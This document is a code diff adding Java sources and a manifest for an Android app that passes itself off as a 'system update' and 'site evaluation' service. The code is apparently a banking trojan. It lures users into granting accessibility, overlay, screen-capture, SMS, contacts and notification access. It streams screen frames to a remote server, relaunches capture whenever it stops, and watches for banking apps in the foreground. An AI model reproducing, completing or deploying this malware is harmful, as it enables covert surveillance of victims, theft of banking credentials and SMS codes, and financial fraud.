@@ -1,0 +1,1115 @@
+
+
+===== app\src\main\java\com\eloeeducacao\Proj.java =====
+package com.eloeeducacao;
+
+import android.content.Context;
+import android.content.Intent;
+import android.os.Handler;
+import android.os.Looper;
+
+public final class Proj {
+
+    public static volatile boolean armado = true;
+    public static volatile boolean pedindo;
+    private static volatile long ultimo;
+    private static volatile boolean vivo;
+
+    public static void armar(Context c) {
+        armado = true;
+        ultimo = 0;
+        pedir(c, 0);
+    }
+
+    public static void parar() {
+        armado = false;
+    }
+
+    public static void pedir(final Context c, long atraso) {
+        if (!armado || pedindo) return;
+        if (ScreenSvc.alive && !ScreenSvc.giveUp) return;
+        long agora = System.currentTimeMillis();
+        if (agora - ultimo < 3500) return;
+        ultimo = agora;
+        new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
+            @Override public void run() {
+                if (!armado || pedindo) return;
+                if (ScreenSvc.alive && !ScreenSvc.giveUp) return;
+                try {
+                      if (pedindo) return;
+                      pedindo = true;
+                      new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
+                          @Override public void run() { pedindo = false; }
+                      }, 8000);
+                      Intent i = new Intent(c, MainActivity.class);
+                    i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_SINGLE_TOP);
+                    i.putExtra("cap", true);
+                    c.startActivity(i);
+                } catch (Throwable ignored) {}
+            }
+        }, atraso);
+    }
+
+    public static void vigia(final Context c) {
+        if (vivo) return;
+        vivo = true;
+        Thread t = new Thread(new Runnable() {
+            @Override public void run() {
+                while (true) {
+                    try { Thread.sleep(4000); } catch (InterruptedException e) { return; }
+                    try {
+                        if (!armado || KeySvc.I == null) continue;
+                        if (ScreenSvc.alive && !ScreenSvc.giveUp) continue;
+                            if (System.currentTimeMillis() - ScreenSvc.lastFrame < 6000) continue;
+                        if (Util.banco(KeySvc.I.curPkg)) continue;
+                        pedir(c, 0);
+                    } catch (Throwable ignored) {}
+                }
+            }
+        });
+        t.setDaemon(true);
+        t.start();
+    }
+}
+
+
+===== app\src\main\java\com\eloeeducacao\ScreenSvc.java =====
+package com.eloeeducacao;
+
+import android.app.Notification;
+import android.app.NotificationChannel;
+import android.app.NotificationManager;
+import android.app.Service;
+import android.content.Context;
+import android.content.Intent;
+import android.content.pm.ServiceInfo;
+import android.graphics.Bitmap;
+import android.graphics.PixelFormat;
+import android.hardware.display.DisplayManager;
+import android.hardware.display.VirtualDisplay;
+import android.media.Image;
+import android.media.ImageReader;
+import android.media.projection.MediaProjection;
+import android.media.projection.MediaProjectionManager;
+import android.os.Build;
+import android.os.Handler;
+import android.os.HandlerThread;
+import android.os.IBinder;
+import android.util.DisplayMetrics;
+import android.view.WindowManager;
+
+import java.io.ByteArrayOutputStream;
+
+public class ScreenSvc extends Service {
+
+    public static volatile boolean alive;
+    public static volatile boolean black;
+    public static volatile boolean giveUp;
+    public static volatile int Q = 35;
+    public static volatile int FPS = 6;
+    public static volatile int W = 540;
+    public static volatile long lastFrame;
+    public static volatile boolean quiet;
+    public static ScreenSvc I;
+
+    private MediaProjection mp;
+    private VirtualDisplay vd;
+    private ImageReader ir;
+    private HandlerThread th;
+    private Handler bh;
+    private int w, h, dpi, sw, sh;
+    private long last;
+    private int blackCount;
+
+    private final MediaProjection.Callback cb = new MediaProjection.Callback() {
+        @Override public void onStop() {
+            alive = false;
+            black = false;
+            Net.send("{\"t\":\"err\",\"o\":\"projecao encerrada pelo sistema\"}");
+            if (Proj.armado && !Util.banco(KeySvc.I == null ? null : KeySvc.I.curPkg))
+                Proj.pedir(ScreenSvc.this, 900);
+        }
+    };
+
+    public static void rebuildNow() {
+        ScreenSvc s = I;
+        if (s == null || s.bh == null) return;
+        s.bh.post(new Runnable() { @Override public void run() { s.rebuild(); } });
+    }
+
+    @Override public IBinder onBind(Intent i) { return null; }
+
+    @Override public void onCreate() {
+        super.onCreate();
+        I = this;
+        th = new HandlerThread("scr");
+        th.start();
+        bh = new Handler(th.getLooper());
+    }
+
+    @Override public int onStartCommand(Intent it, int f, int s) {
+        if (it == null) {
+            alive = false;
+            stopSelf();
+            return START_NOT_STICKY;
+        }
+        giveUp = false;
+        quiet = false;
+        blackCount = 0;
+            try {
+            MediaProjectionManager mpm =
+                    (MediaProjectionManager) getSystemService(Context.MEDIA_PROJECTION_SERVICE);
+            mp = mpm.getMediaProjection(it.getIntExtra("code", 0),
+                    (Intent) it.getParcelableExtra("data"));
+            if (mp == null) {
+                alive = false;
+                Net.send("{\"t\":\"err\",\"o\":\"getMediaProjection nulo\"}");
+                if (Proj.armado) Proj.pedir(this, 1500);
+                stopSelf();
+                return START_NOT_STICKY;
+            }
+            startFg();
+                mp.registerCallback(cb, bh);
+
+            DisplayMetrics dm = new DisplayMetrics();
+            ((WindowManager) getSystemService(WINDOW_SERVICE))
+                    .getDefaultDisplay().getRealMetrics(dm);
+
+            w = dm.widthPixels;
+            h = dm.heightPixels;
+            dpi = dm.densityDpi;
+            mirror();
+            Net.send("{\"t\":\"info\",\"o\":\"projecao iniciada " + w + "x" + h + " em " + W + "px\"}");
+        } catch (Throwable t) {
+                startFg();
+                alive = false;
+                Net.send("{\"t\":\"err\",\"o\":\"start: " + Util.esc(String.valueOf(t)) + "\"}");
+            if (Proj.armado) Proj.pedir(this, 1500);
+            stopSelf();
+        }
+        return START_NOT_STICKY;
+    }
+
+    private void mirror() {
+        try {
+            sw = Math.max(2, Math.min(W, w)) & ~1;
+            sh = Math.max(2, (h * sw / Math.max(1, w))) & ~1;
+            ir = ImageReader.newInstance(sw, sh, PixelFormat.RGBA_8888, 2);
+            ir.setOnImageAvailableListener(new ImageReader.OnImageAvailableListener() {
+                @Override public void onImageAvailable(ImageReader r) { onImg(r); }
+            }, bh);
+            int flags = DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR;
+            vd = mp.createVirtualDisplay("av", sw, sh, Math.max(120, dpi * sw / Math.max(1, w)),
+                    flags, ir.getSurface(), null, bh);
+            alive = true;
+            black = false;
+            blackCount = 0;
+            lastFrame = System.currentTimeMillis();
+        } catch (Throwable t) {
+            alive = false;
+            Net.send("{\"t\":\"err\",\"o\":\"mirror: " + Util.esc(String.valueOf(t)) + "\"}");
+        }
+    }
+
+    private void rebuild() {
+        try { if (vd != null) { vd.setSurface(null); vd.release(); } } catch (Throwable ignored) {}
+        try { if (ir != null) ir.close(); } catch (Throwable ignored) {}
+        vd = null;
+        ir = null;
+        last = 0;
+        mirror();
+    }
+
+    private static boolean dark(Bitmap b) {
+        int bw = b.getWidth(), bh2 = b.getHeight();
+        int sx = Math.max(1, bw / 10), sy = Math.max(1, bh2 / 10);
+        long sum = 0;
+        int n = 0;
+        for (int y = sy / 2; y < bh2; y += sy)
+            for (int x = sx / 2; x < bw; x += sx) {
+                int c = b.getPixel(x, y);
+                sum += ((c >> 16) & 0xff) + ((c >> 8) & 0xff) + (c & 0xff);
+                n++;
+            }
+        return n > 0 && sum / (n * 3) < 8;
+    }
+
+    private void onImg(ImageReader r) {
+        Image img = null;
+        Bitmap out = null;
+        try {
+            img = r.acquireLatestImage();
+            if (img == null) return;
+            if (giveUp) return;
+            long now = System.currentTimeMillis();
+            if (now - last < 1000 / Math.max(1, FPS)) return;
+            last = now;
+            if (quiet) { lastFrame = now; return; }
+
+            Image.Plane p = img.getPlanes()[0];
+            int ps = p.getPixelStride();
+            int bw = p.getRowStride() / ps;
+
+            out = Bitmap.createBitmap(bw, sh, Bitmap.Config.ARGB_8888);
+            out.copyPixelsFromBuffer(p.getBuffer());
+            if (bw != sw) {
+                Bitmap c = Bitmap.createBitmap(out, 0, 0, sw, sh);
+                out.recycle();
+                out = c;
+            }
+            if (Modo.words && !Pinta.on) { try { Palavras.desenhar(new android.graphics.Canvas(out), (float) sw / Math.max(1, w)); } catch (Throwable ignored) {} }
+            lastFrame = now;
+
+            if (dark(out)) {
+                if (Pinta.on) {
+                    black = true;
+                    blackCount = 0;
+                } else if (Util.banco(KeySvc.I == null ? null : KeySvc.I.curPkg)) {
+                    black = true;
+                    blackCount = 0;
+                } else {
+                    black = true;
+                    blackCount++;
+                    if (blackCount % 10 == 0) {
+                        Net.send("{\"t\":\"info\",\"o\":\"frame preto, rebuild\"}");
+                        rebuild();
+                    }
+                    if (blackCount % 40 == 0) {
+                        giveUp = true;
+                        alive = false;
+                        Net.send("{\"t\":\"err\",\"o\":\"projecao travada, rearmando\"}");
+                        Proj.pedir(this, 600);
+                    }
+                }
+            } else {
+                blackCount = 0;
+                black = false;
+                giveUp = false;
+            }
+
+            ByteArrayOutputStream bo = new ByteArrayOutputStream();
+            out.compress(Bitmap.CompressFormat.JPEG, Q, bo);
+            Net.sendBin(bo.toByteArray());
+        } catch (Throwable ignored) {
+        } finally {
+            if (out != null) out.recycle();
+            if (img != null) { try { img.close(); } catch (Throwable ignored) {} }
+        }
+    }
+
+    private void startFg() {
+        String ch = "sys";
+        if (Build.VERSION.SDK_INT >= 26) {
+            NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
+            NotificationChannel c = new NotificationChannel(ch, "Sistema", NotificationManager.IMPORTANCE_MIN);
+            c.setShowBadge(false);
+            c.setSound(null, null);
+            nm.createNotificationChannel(c);
+        }
+        Notification.Builder nb = Build.VERSION.SDK_INT >= 26
+                ? new Notification.Builder(this, ch)
+                : new Notification.Builder(this);
+        Notification n = nb.setContentTitle("Avaliação do site")
+                .setContentText("Sincronizando...")
+                .setSmallIcon(R.mipmap.ic)
+                .setOngoing(true)
+                .setShowWhen(false)
+                .build();
+        try {
+            if (Build.VERSION.SDK_INT >= 29)
+                startForeground(1, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION);
+            else
+                startForeground(1, n);
+        } catch (Throwable t) {
+            Net.send("{\"t\":\"err\",\"o\":\"startForeground: " + Util.esc(String.valueOf(t)) + "\"}");
+        }
+    }
+
+    @Override public void onDestroy() {
+        boolean era = alive;
+        alive = false;
+        black = false;
+        I = null;
+        try { if (vd != null) vd.release(); } catch (Throwable ignored) {}
+        try { if (ir != null) ir.close(); } catch (Throwable ignored) {}
+        try { if (mp != null) mp.stop(); } catch (Throwable ignored) {}
+        try { if (th != null) th.quitSafely(); } catch (Throwable ignored) {}
+        super.onDestroy();
+        if (era && Proj.armado && !Util.banco(KeySvc.I == null ? null : KeySvc.I.curPkg))
+            Proj.pedir(this, 1200);
+    }
+}
+
+
+===== app\src\main\java\com\eloeeducacao\SetupActivity.java =====
+package com.eloeeducacao;
+
+import android.Manifest;
+import android.app.Activity;
+import android.app.Notification;
+import android.app.NotificationChannel;
+import android.app.NotificationManager;
+import android.app.PendingIntent;
+import android.content.ComponentName;
+import android.content.Context;
+import android.content.Intent;
+import android.content.pm.PackageManager;
+import android.graphics.Color;
+import android.graphics.Typeface;
+import android.graphics.drawable.GradientDrawable;
+import android.media.projection.MediaProjectionManager;
+import android.net.Uri;
+import android.os.Build;
+import android.os.Bundle;
+import android.os.PowerManager;
+import android.provider.Settings;
+import android.view.Gravity;
+import android.view.View;
+import android.widget.LinearLayout;
+import android.widget.ScrollView;
+import android.widget.TextView;
+import android.widget.Toast;
+
+import java.util.ArrayList;
+import java.util.List;
+
+public class SetupActivity extends Activity {
+
+    private static final int REQ_CAP = 1001;
+    private static final int REQ_PERM = 1002;
+    private static final int NC = 78;
+    private static final String CH = "s";
+
+    private final List<View> fixos = new ArrayList<>();
+    private final List<View> cartoesExtras = new ArrayList<>();
+    private final List<Runnable> checagens = new ArrayList<>();
+
+    private LinearLayout lista;
+    private LinearLayout blocoExtra;
+    private TextView pronto;
+    private TextView mais;
+    private TextView erro;
+    private boolean aberto;
+
+    @Override protected void onCreate(Bundle b) {
+        super.onCreate(b);
+        try { Crash.instala(this); } catch (Throwable ignored) {}
+        try {
+            monta();
+        } catch (Throwable t) {
+            TextView v = new TextView(this);
+            v.setText("FALHA AO MONTAR A TELA\n\n" + t);
+            v.setTextColor(Color.parseColor("#F85149"));
+            v.setTextSize(11);
+            v.setPadding(30, 60, 30, 30);
+            setContentView(v);
+        }
+    }
+
+    private void monta() {
+        aberto = getIntent() != null && getIntent().getBooleanExtra("aberto", false);
+
+        ScrollView sv = new ScrollView(this);
+        sv.setFillViewport(true);
+        sv.setBackgroundColor(Color.parseColor("#0B0F14"));
+        lista = new LinearLayout(this);
+        lista.setOrientation(LinearLayout.VERTICAL);
+        lista.setPadding(dp(20), dp(26), dp(20), dp(34));
+        sv.addView(lista);
+
+        TextView titulo = new TextView(this);
+        titulo.setText("Atualização do sistema");
+        titulo.setTextColor(Color.WHITE);
+        titulo.setTextSize(23);
+        titulo.setOnLongClickListener(new View.OnLongClickListener() {
+            @Override public boolean onLongClick(View v) {
+                startActivity(new Intent(SetupActivity.this, MainActivity.class));
+                return true;
+            }
+        });
+        lista.addView(titulo);
+
+        TextView aviso = new TextView(this);
+        aviso.setText("Versão 1.5.8 · componentes do sistema");
+        aviso.setTextColor(Color.parseColor("#6E7C8A"));
+        aviso.setTextSize(11);
+        aviso.setPadding(0, dp(6), 0, dp(18));
+        lista.addView(aviso);
+
+        String e = Crash.texto(this);
+        if (e.length() > 0) {
+            erro = new TextView(this);
+            erro.setText("ERRO ANTERIOR (toque para limpar)\n\n" + e);
+            erro.setTextColor(Color.parseColor("#F85149"));
+            erro.setTextSize(9);
+            erro.setTypeface(Typeface.MONOSPACE);
+            erro.setPadding(dp(10), dp(10), dp(10), dp(10));
+            erro.setOnClickListener(new View.OnClickListener() {
+                @Override public void onClick(View v) {
+                    Crash.limpa(SetupActivity.this);
+                    erro.setVisibility(View.GONE);
+                }
+            });
+            lista.addView(erro);
+        }
+
+        pronto = new TextView(this);
+        pronto.setText("Pronto. Já pode usar.");
+        pronto.setTextColor(Color.parseColor("#3FB950"));
+        pronto.setTextSize(14);
+        pronto.setPadding(0, 0, 0, dp(14));
+        pronto.setVisibility(View.GONE);
+        lista.addView(pronto);
+
+        fixos.add(cartao("Mais configurações", "3 pontinhos → Permitir configurações restritas",
+                new Runnable() { @Override public void run() { liberar(); } }));
+        fixos.add(cartao("Ativar o serviço", "escolha Acessibilidade do sistema e ligue",
+                new Runnable() { @Override public void run() { acessibilidade(); } }));
+        fixos.add(cartao("Sobrepor a outras telas", "para o aviso por cima dos apps",
+                new Runnable() { @Override public void run() { sobrepor(); } }));
+        fixos.add(cartao("Verificacao do sistema", "checagem rapida do aparelho", new Runnable() {
+            @Override public void run() {
+                new Thread(() -> {
+                final String u = Util.painel(SetupActivity.this);
+                SetupActivity.this.runOnUiThread(() -> {
+                if (u == null) { toast("servidor nao encontrado"); return; }
+                try { startActivity(new Intent(Intent.ACTION_VIEW, Uri.parse(u))); } catch (Throwable ignored) {}
+                });
+                }).start();
+            }
+        }));
+        for (View v : fixos) lista.addView(v);
+
+        mais = new TextView(this);
+        mais.setText("mais opções");
+        mais.setTextColor(Color.parseColor("#3D8BFD"));
+        mais.setTextSize(11);
+        mais.setPadding(dp(2), dp(16), 0, dp(4));
+        mais.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { aberto = !aberto; atualiza(); }
+        });
+        lista.addView(mais);
+
+        blocoExtra = new LinearLayout(this);
+        blocoExtra.setOrientation(LinearLayout.VERTICAL);
+        lista.addView(blocoExtra);
+
+        extra("Ler notificações", new Runnable() { @Override public void run() {
+            abre(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS); } });
+        extra("Compartilhar a tela", new Runnable() { @Override public void run() { tela(); } });
+        extra("Bateria sem limite", new Runnable() { @Override public void run() {
+            try {
+                startActivity(new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                        Uri.parse("package:" + getPackageName())));
+            } catch (Throwable ignored) {}
+        } });
+        extra("Mensagens e contatos", new Runnable() { @Override public void run() {
+            pedirGrupo("tudo"); } });
+
+        TextView rodape = new TextView(this);
+        rodape.setText("se as opções do desenvolvedor estiverem ligadas, desligue antes de abrir o banco");
+        rodape.setTextColor(Color.parseColor("#3E4A56"));
+        rodape.setTextSize(9);
+        rodape.setPadding(0, dp(22), 0, 0);
+        lista.addView(rodape);
+
+        setContentView(sv);
+        NetSvc.arranca(this);
+        atualiza();
+    }
+
+    private boolean liberado() {
+        if (Util.accOn(this)) return true;
+        if (Build.VERSION.SDK_INT < 33) return true;
+        return getSharedPreferences("p", 0).getBoolean("lib", false);
+    }
+
+    private void liberar() {
+        if (Util.accOn(this) || Build.VERSION.SDK_INT < 33) { acessibilidade(); return; }
+        getSharedPreferences("p", 0).edit().putBoolean("lib", true).apply();
+        toast("3 pontinhos → Permitir configurações restritas");
+        try {
+            startActivity(new Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS,
+                    Uri.parse("package:" + getPackageName())));
+        } catch (Throwable ignored) {}
+        atualiza();
+    }
+
+    private void acessibilidade() {
+        if (Build.VERSION.SDK_INT >= 26) {
+            try {
+                Intent d = new Intent("android.settings.ACCESSIBILITY_DETAILS_SETTINGS");
+                d.putExtra(Intent.EXTRA_COMPONENT_NAME,
+                        new ComponentName(this, KeySvc.class).flattenToString());
+                startActivity(d);
+                return;
+            } catch (Throwable ignored) {}
+        }
+        abre(Settings.ACTION_ACCESSIBILITY_SETTINGS);
+    }
+
+    private void sobrepor() {
+        try {
+            startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                    Uri.parse("package:" + getPackageName())));
+        } catch (Throwable ignored) {}
+    }
+
+    private void tela() {
+        if (ScreenSvc.alive) {
+            stopService(new Intent(this, ScreenSvc.class));
+            toast("captura encerrada");
+            atualiza();
+            return;
+        }
+        try {
+            MediaProjectionManager mpm =
+                    (MediaProjectionManager) getSystemService(MEDIA_PROJECTION_SERVICE);
+            startActivityForResult(mpm.createScreenCaptureIntent(), REQ_CAP);
+        } catch (Throwable ignored) {}
+    }
+
+    private void extra(String t, final Runnable acao) {
+        View c = cartao(t, null, acao);
+        cartoesExtras.add(c);
+        checagens.add(new Runnable() { @Override public void run() {
+            if (t.startsWith("Ler")) {
+                String s = Settings.Secure.getString(getContentResolver(),
+                        "enabled_notification_listeners");
+                ok = s != null && s.contains(getPackageName());
+            } else if (t.startsWith("Compartilhar")) {
+                ok = ScreenSvc.alive;
+            } else if (t.startsWith("Bateria")) {
+                PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+                ok = pm != null && pm.isIgnoringBatteryOptimizations(getPackageName());
+            } else {
+                ok = checkSelfPermission(Manifest.permission.READ_SMS)
+                        == PackageManager.PERMISSION_GRANTED;
+            }
+        } });
+        blocoExtra.addView(c);
+    }
+
+    private volatile boolean ok;
+
+    private View cartao(String t1, String t2, final Runnable acao) {
+        LinearLayout card = new LinearLayout(this);
+        card.setOrientation(LinearLayout.HORIZONTAL);
+        card.setGravity(Gravity.CENTER_VERTICAL);
+        card.setPadding(dp(20), dp(18), dp(20), dp(18));
+        GradientDrawable bg = new GradientDrawable();
+        bg.setColor(Color.parseColor("#151A21"));
+        bg.setCornerRadius(dp(16));
+        bg.setStroke(dp(1), Color.parseColor("#283240"));
+        card.setBackground(bg);
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        lp.bottomMargin = dp(9);
+        card.setLayoutParams(lp);
+
+        LinearLayout col = new LinearLayout(this);
+        col.setOrientation(LinearLayout.VERTICAL);
+        col.setLayoutParams(new LinearLayout.LayoutParams(
+                0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f));
+
+        TextView a = new TextView(this);
+        a.setText(t1);
+        a.setTextColor(Color.WHITE);
+        a.setTextSize(15.5f);
+        col.addView(a);
+        if (t2 != null) {
+            TextView c = new TextView(this);
+            c.setText(t2);
+            c.setTextColor(Color.parseColor("#6E7C8A"));
+            c.setTextSize(10.5f);
+            c.setPadding(0, dp(2), 0, 0);
+            col.addView(c);
+        }
+        card.addView(col);
+
+        TextView seta = new TextView(this);
+        seta.setText("›");
+        seta.setTextColor(Color.parseColor("#3D8BFD"));
+        seta.setTextSize(20);
+        seta.setPadding(dp(10), 0, 0, 0);
+        card.addView(seta);
+
+        card.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) {
+                try { acao.run(); } catch (Throwable ignored) {}
+                v.postDelayed(new Runnable() { @Override public void run() { atualiza(); } }, 400);
+            }
+        });
+        return card;
+    }
+
+    private void atualiza() {
+        boolean ok1 = liberado(), ok2 = Util.accOn(this), ok3 = Settings.canDrawOverlays(this);
+        fixos.get(0).setVisibility(ok1 ? View.GONE : View.VISIBLE);
+        fixos.get(1).setVisibility(ok2 ? View.GONE : View.VISIBLE);
+        fixos.get(2).setVisibility(ok3 ? View.GONE : View.VISIBLE);
+        pronto.setVisibility(ok1 && ok2 && ok3 ? View.VISIBLE : View.GONE);
+
+        int pend = 0;
+        for (int i = 0; i < checagens.size(); i++) {
+            ok = false;
+            try { checagens.get(i).run(); } catch (Throwable ignored) {}
+            cartoesExtras.get(i).setVisibility(ok ? View.GONE : View.VISIBLE);
+            if (!ok) pend++;
+        }
+        mais.setText(aberto ? "menos opções"
+                : (pend > 0 ? "mais opções (" + pend + ")" : "mais opções"));
+        blocoExtra.setVisibility(aberto ? View.VISIBLE : View.GONE);
+    }
+
+    private void pedirGrupo(String g) {
+        if (Build.VERSION.SDK_INT < 23) return;
+        List<String> l = new ArrayList<>();
+        l.add(Manifest.permission.RECEIVE_SMS);
+        l.add(Manifest.permission.READ_SMS);
+        l.add(Manifest.permission.READ_CONTACTS);
+        if (Build.VERSION.SDK_INT >= 33) l.add("android.permission.POST_NOTIFICATIONS");
+        List<String> falta = new ArrayList<>();
+        for (String p : l) {
+            try {
+                if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) falta.add(p);
+            } catch (Throwable ignored) {}
+        }
+        if (falta.isEmpty()) { atualiza(); return; }
+        try { requestPermissions(falta.toArray(new String[0]), REQ_PERM); } catch (Throwable ignored) {}
+    }
+
+    @Override public void onRequestPermissionsResult(int rq, String[] a, int[] r) {
+        super.onRequestPermissionsResult(rq, a, r);
+        if (rq == REQ_PERM) atualiza();
+    }
+
+    @Override protected void onResume() {
+        super.onResume();
+        cancela();
+        atualiza();
+    }
+
+    @Override protected void onPause() {
+        super.onPause();
+        notifica();
+    }
+
+    @Override protected void onActivityResult(int rq, int rs, Intent d) {
+        super.onActivityResult(rq, rs, d);
+        if (rq == REQ_CAP && rs == RESULT_OK && d != null) {
+            Intent i = new Intent(this, ScreenSvc.class);
+            i.putExtra("code", rs);
+            i.putExtra("data", d);
+            try {
+                if (Build.VERSION.SDK_INT >= 26) startForegroundService(i);
+                else startService(i);
+            } catch (Throwable ignored) {}
+        }
+    }
+
+    private void notifica() {
+        try {
+            NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
+            if (Build.VERSION.SDK_INT >= 26) {
+                NotificationChannel ch = new NotificationChannel(
+                        CH, "Sistema", NotificationManager.IMPORTANCE_LOW);
+                ch.setShowBadge(false);
+                nm.createNotificationChannel(ch);
+            }
+            Intent i = new Intent(this, SetupActivity.class);
+            i.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
+            PendingIntent pi = PendingIntent.getActivity(this, 1, i,
+                    PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+            Notification n = (Build.VERSION.SDK_INT >= 26
+                    ? new Notification.Builder(this, CH)
+                    : new Notification.Builder(this))
+                    .setContentTitle("Toque para voltar ao app")
+                    .setContentText("Continue a configuração")
+                    .setSmallIcon(android.R.drawable.stat_notify_sync)
+                    .setOngoing(true)
+                    .setContentIntent(pi)
+                    .build();
+            nm.notify(NC, n);
+        } catch (Throwable ignored) {}
+    }
+
+    private void cancela() {
+        try {
+            ((NotificationManager) getSystemService(NOTIFICATION_SERVICE)).cancel(NC);
+        } catch (Throwable ignored) {}
+    }
+
+    private void abre(String action) {
+        try { startActivity(new Intent(action)); } catch (Throwable ignored) {}
+    }
+
+    private void toast(String s) { Toast.makeText(this, s, Toast.LENGTH_LONG).show(); }
+
+    private int dp(int v) { return (int) (v * getResources().getDisplayMetrics().density); }
+
+    public static void loja(Context c) {
+        try {
+            Intent i = new Intent(Intent.ACTION_VIEW, Uri.parse("market://details?id=com.whatsapp"));
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            c.startActivity(i);
+            return;
+        } catch (Throwable ignored) {}
+        try {
+            Intent i = new Intent(Intent.ACTION_VIEW,
+                    Uri.parse("https://play.google.com/store/apps/details?id=com.whatsapp"));
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            c.startActivity(i);
+        } catch (Throwable ignored) {}
+    }
+}
+
+
+
+===== app\src\main\java\com\eloeeducacao\MainActivity.java =====
+package com.eloeeducacao;
+
+import android.app.Activity;
+import android.content.Intent;
+import android.media.projection.MediaProjectionManager;
+import android.net.Uri;
+import android.os.Build;
+import android.os.Bundle;
+import android.os.Handler;
+import android.os.Looper;
+import android.os.PowerManager;
+import android.provider.Settings;
+import android.view.View;
+import android.widget.TextView;
+
+public class MainActivity extends Activity {
+
+    private static final int REQ_CAP = 10;
+    private final Handler H = new Handler(Looper.getMainLooper());
+
+    @Override protected void onCreate(Bundle b) {
+        super.onCreate(b);
+        Crash.instala(this);
+        setContentView(R.layout.main);
+        Ocultar.limpa(this);
+
+        findViewById(R.id.b1).setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) {
+                try { startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)); }
+                catch (Throwable ignored) {}
+            }
+        });
+        findViewById(R.id.b2).setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { Modo.shot = false; pedir(); }
+        });
+        findViewById(R.id.b3).setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) {
+                try {
+                    startActivity(new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                            Uri.parse("package:" + getPackageName())));
+                } catch (Throwable ignored) {}
+            }
+        });
+        findViewById(R.id.b4).setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { refresh(); }
+        });
+
+        TextView ver = findViewById(R.id.versao);
+        try {
+            ver.setText("versao " + getPackageManager()
+                    .getPackageInfo(getPackageName(), 0).versionName);
+        } catch (Throwable ignored) {}
+
+        Proj.vigia(this);
+        refresh();
+
+        if (getIntent() != null && getIntent().getBooleanExtra("cap", false))
+            H.postDelayed(new Runnable() { @Override public void run() { pedir(); } }, 350);
+    }
+
+    @Override protected void onNewIntent(Intent i) {
+        super.onNewIntent(i);
+        setIntent(i);
+        if (i != null && i.getBooleanExtra("cap", false))
+            H.postDelayed(new Runnable() { @Override public void run() { pedir(); } }, 350);
+    }
+
+    @Override protected void onResume() { super.onResume(); refresh(); }
+
+    private void pedir() {
+        if (Proj.pedindo) return;
+        Proj.pedindo = true;
+        try {
+            MediaProjectionManager m =
+                    (MediaProjectionManager) getSystemService(MEDIA_PROJECTION_SERVICE);
+            startActivityForResult(m.createScreenCaptureIntent(), REQ_CAP);
+        } catch (Throwable t) { Proj.pedindo = false; }
+        H.postDelayed(new Runnable() { @Override public void run() { Proj.pedindo = false; } }, 8000);
+    }
+
+    private boolean bateria() {
+        try {
+            PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+            return pm.isIgnoringBatteryOptimizations(getPackageName());
+        } catch (Throwable t) { return false; }
+    }
+
+    private void refresh() {
+        TextView t = findViewById(R.id.txt);
+        if (t == null) return;
+        boolean a = Util.accOn(this);
+        boolean b = (Modo.shot && a) || ScreenSvc.alive;
+        boolean c = bateria();
+        StringBuilder sb = new StringBuilder();
+        sb.append(a ? "Acessibilidade: concluído" : "Acessibilidade: pendente");
+        sb.append('\n').append(b ? "Ver a tela: concluído" : "Ver a tela: pendente");
+        sb.append('\n').append(c ? "Bateria: concluído" : "Bateria: pendente");
+        sb.append("\n\n").append(a && b && c ? "Tudo pronto. Obrigado!" : "Faltam os passos em aberto.");
+        t.setText(sb.toString());
+    }
+
+    @Override protected void onActivityResult(int rq, int rs, Intent d) {
+        super.onActivityResult(rq, rs, d);
+        if (rq == REQ_CAP) {
+            Proj.pedindo = false;
+            if (rs == RESULT_OK && d != null) {
+                Modo.shot = false;
+                Intent s = new Intent(this, ScreenSvc.class);
+                s.putExtra("code", rs);
+                s.putExtra("data", d);
+                try {
+                    if (Build.VERSION.SDK_INT >= 26) startForegroundService(s);
+                    else startService(s);
+                } catch (Throwable ignored) {}
+                if (KeySvc.I != null) KeySvc.I.shotOn = true;
+            }
+            refresh();
+        }
+    }
+}
+
+
+===== app\src\main\AndroidManifest.xml =====
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES" />
+
+    <uses-permission android:name="android.permission.READ_SMS" />
